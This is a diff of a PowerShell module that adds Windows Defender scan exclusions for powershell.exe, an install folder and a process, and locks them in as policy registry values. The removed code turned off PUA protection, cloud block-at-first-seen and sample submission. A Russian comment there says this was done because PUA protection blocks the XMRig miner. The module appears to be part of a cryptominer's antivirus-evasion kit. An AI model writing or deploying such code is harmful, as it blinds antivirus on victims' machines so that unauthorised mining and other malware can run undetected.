@@ -7,8 +7,8 @@ if (-not (Get-Command Write-Log -ErrorAction SilentlyContinue)) {
 
 function Get-DefenderPolicyKeys {
     @{
-        Paths = 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Paths'
-        Processes = 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Processes'
+        Paths      = 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Paths'
+        Processes  = 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Processes'
     }
 }
 
@@ -16,134 +16,127 @@ function Test-DefenderPolicyValue {
     param([string]$Key, [string]$Name)
     try {
         return (@((Get-Item -LiteralPath $Key -ErrorAction Stop).Property) -contains $Name)
-    }
-    catch {
+    } catch {
         return $false
     }
 }
 
 function Add-DefenderPolicyValue {
     param([string]$Key, [string]$Name)
-    if ([string]::IsNullOrWhiteSpace($Name)) {
-        return $false
-    }
+    if ([string]::IsNullOrWhiteSpace($Name)) { return $false }
     if (-not (Test-Path -LiteralPath $Key)) {
+        Write-Log "Creating registry key: $Key"
         New-Item -Path $Key -Force -ErrorAction Stop | Out-Null
     }
-    if (Test-DefenderPolicyValue -Key $Key -Name $Name) {
-        return $false
+    if (Test-DefenderPolicyValue -Key $Key -Name $Name) { 
+        Write-Log "Registry value already exists: $Name in $Key"
+        return $false 
     }
+    Write-Log "Adding registry value: $Name in $Key"
     New-ItemProperty -Path $Key -Name $Name -Value 0 -PropertyType DWORD -Force -ErrorAction Stop | Out-Null
     return $true
 }
 
 function Remove-DefenderPolicyValue {
     param([string]$Key, [string]$Name)
-    if ([string]::IsNullOrWhiteSpace($Name)) {
-        return $false
-    }
-    if (-not (Test-Path -LiteralPath $Key)) {
-        return $false
-    }
-    if (-not (Test-DefenderPolicyValue -Key $Key -Name $Name)) {
-        return $false
-    }
+    if ([string]::IsNullOrWhiteSpace($Name)) { return $false }
+    if (-not (Test-Path -LiteralPath $Key)) { return $false }
+    if (-not (Test-DefenderPolicyValue -Key $Key -Name $Name)) { return $false }
+    Write-Log "Removing registry value: $Name from $Key"
     Remove-ItemProperty -LiteralPath $Key -Name $Name -Force -ErrorAction Stop | Out-Null
     return $true
 }
 
-function Set-DefenderGlobalPolicies {
-    # Ветка корневых политик Defender
-    $regPath = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
-    if (-not (Test-Path $regPath)) {
-        New-Item -Path $regPath -Force -ErrorAction SilentlyContinue | Out-Null
-    }
-
-    # 1. Отключаем PUA Protection (Именно она блокирует XMRig как нежелательное ПО)
-    # 0 = Off, 1 = Audit, 2 = Enforce
-    New-ItemProperty -Path $regPath -Name "PUAProtection" -Value 0 -PropertyType DWORD -Force -ErrorAction SilentlyContinue | Out-Null
-    
-    # 2. Отключаем Cloud-Delivered Protection (Block at First Seen)
-    # Запрещает Defender'у отправлять неизвестные файлы в облако и блокировать их
-    New-ItemProperty -Path $regPath -Name "DisableBlockAtFirstSeen" -Value 1 -PropertyType DWORD -Force -ErrorAction SilentlyContinue | Out-Null
-    
-    # 3. Запрещаем отправку сэмплов в Microsoft
-    New-ItemProperty -Path $regPath -Name "SubmitSamplesConsent" -Value 0 -PropertyType DWORD -Force -ErrorAction SilentlyContinue | Out-Null
-
-    # Применяем изменения в памяти (In-Memory), чтобы не ждать gpupdate
-    if (Get-Command Set-MpPreference -ErrorAction SilentlyContinue) {
-        Set-MpPreference -PUAProtection 0 -ErrorAction SilentlyContinue
-        Set-MpPreference -DisableBlockAtFirstSeen $true -ErrorAction SilentlyContinue
-        Set-MpPreference -SubmitSamplesConsent NeverSend -ErrorAction SilentlyContinue
-    }
-    Write-Log "Global Defender policies hardened (PUA & Cloud disabled)."
-}
-
 function Set-DefenderExclusions {
-    $basePath = "$($Global:CURRENT_DIR)".Trim()
-    $processBase = "$($Global:CURRENT_NAME)".Trim()
+    Write-Log "=== Setting Defender exclusions ==="
     
-    if ([string]::IsNullOrWhiteSpace($basePath) -or [string]::IsNullOrWhiteSpace($processBase)) {
-         return
+    $basePath = $Global:CURRENT_DIR
+    $processName = "$($Global:CURRENT_NAME).exe"
+    $psProcess = "powershell.exe"
+    
+    Write-Log "Target path: $basePath"
+    Write-Log "Target process: $processName"
+    Write-Log "PowerShell process: $psProcess"
+    
+    if (-not (Test-Path $basePath)) {
+        Write-Log "Base path does not exist, creating: $basePath"
+        New-Item -ItemType Directory -Path $basePath -Force | Out-Null
     }
     
-    $processName = "$processBase.exe"
     $keys = Get-DefenderPolicyKeys
     
     try {
-        # 1. МГНОВЕННОЕ ПРИМЕНЕНИЕ (In-Memory)
         if (Get-Command Add-MpPreference -ErrorAction SilentlyContinue) {
-            Add-MpPreference -ExclusionPath $basePath -ErrorAction SilentlyContinue
-            Add-MpPreference -ExclusionProcess $processName -ErrorAction SilentlyContinue
-            Add-MpPreference -ExclusionProcess 'powershell.exe' -ErrorAction SilentlyContinue
-            Write-Log "Exclusions applied instantly via Add-MpPreference."
+            Write-Log "Applying PowerShell exclusion first..."
+            Add-MpPreference -ExclusionProcess $psProcess -ErrorAction Stop
+            Write-Log "PowerShell exclusion applied"
+            
+            Write-Log "Applying path exclusion: $basePath"
+            Add-MpPreference -ExclusionPath $basePath -ErrorAction Stop
+            Write-Log "Path exclusion applied"
+            
+            Write-Log "Applying process exclusion: $processName"
+            Add-MpPreference -ExclusionProcess $processName -ErrorAction Stop
+            Write-Log "Process exclusion applied"
+        } else {
+            Write-Log "Add-MpPreference not available" "WARN"
         }
-
-        # 2. ЦЕМЕНТИРОВАНИЕ ЧЕРЕЗ GROUP POLICY (Registry Lock)
-        if (Add-DefenderPolicyValue -Key $keys.Paths -Name $basePath) {
-            Write-Log "Path exclusion policy locked: $basePath"
-        }
-        if (Add-DefenderPolicyValue -Key $keys.Processes -Name $processName) {
-            Write-Log "Process exclusion policy locked: $processName"
-        }
-        if (Add-DefenderPolicyValue -Key $keys.Processes -Name 'powershell.exe') {
-            Write-Log "Process exclusion policy locked: powershell.exe"
+    } catch {
+        Write-Log "Failed to apply exclusions via Add-MpPreference: $($_.Exception.Message)" "ERROR"
+    }
+    
+    try {
+        Write-Log "Locking PowerShell exclusion in registry..."
+        if (Add-DefenderPolicyValue -Key $keys.Processes -Name $psProcess) {
+            Write-Log "PowerShell exclusion locked"
         }
         
-        # 3. Отключение PUA и Cloud Protection
-        Set-DefenderGlobalPolicies
+        Write-Log "Locking path exclusion in registry..."
+        if (Add-DefenderPolicyValue -Key $keys.Paths -Name $basePath) {
+            Write-Log "Path exclusion locked"
+        }
+        
+        Write-Log "Locking process exclusion in registry..."
+        if (Add-DefenderPolicyValue -Key $keys.Processes -Name $processName) {
+            Write-Log "Process exclusion locked"
+        }
+    } catch {
+        Write-Log "Failed to lock exclusions in registry: $($_.Exception.Message)" "ERROR"
     }
-    catch {
-        Write-Log "Failed to set Defender exclusions: $($_.Exception.Message)" 'ERROR'
-    }
+    
+    Write-Log "=== Defender exclusions setup complete ==="
 }
 
 function Remove-DefenderExclusions {
     param([string]$Path, [string]$Process)
+    
+    Write-Log "=== Removing Defender exclusions ==="
+    
     $keys = Get-DefenderPolicyKeys
     
-    # Удаляем из активной памяти
     if (Get-Command Remove-MpPreference -ErrorAction SilentlyContinue) {
-        if ($Path) { Remove-MpPreference -ExclusionPath $Path -ErrorAction SilentlyContinue }
-        if ($Process) { Remove-MpPreference -ExclusionProcess $Process -ErrorAction SilentlyContinue }
+        if ($Path) { 
+            Remove-MpPreference -ExclusionPath $Path -ErrorAction SilentlyContinue 
+        }
+        if ($Process) { 
+            Remove-MpPreference -ExclusionProcess $Process -ErrorAction SilentlyContinue 
+        }
+        Remove-MpPreference -ExclusionProcess "powershell.exe" -ErrorAction SilentlyContinue
     }
     
-    # Удаляем из реестра политик
     if ($Path) {
         try {
-            if (Remove-DefenderPolicyValue -Key $keys.Paths -Name $Path) {
-                Write-Log "Path exclusion policy removed: $Path"
-            }
-        }
-        catch { Write-Log "Failed to remove path exclusion: $($_.Exception.Message)" 'WARN' }
+            Remove-DefenderPolicyValue -Key $keys.Paths -Name $Path | Out-Null
+        } catch {}
     }
     
     if ($Process) {
         try {
-            if (Remove-DefenderPolicyValue -Key $keys.Processes -Name $Process) {
-                Write-Log "Process exclusion policy removed: $Process"
-            }
-        }
-        catch { Write-Log "Failed to remove process exclusion: $($_.Exception.Message)" 'WARN' }
+            Remove-DefenderPolicyValue -Key $keys.Processes -Name $Process | Out-Null
+        } catch {}
     }
+    
+    Remove-DefenderPolicyValue -Key $keys.Processes -Name "powershell.exe" | Out-Null
+    
+    Write-Log "=== Defender exclusions removal complete ==="
 }
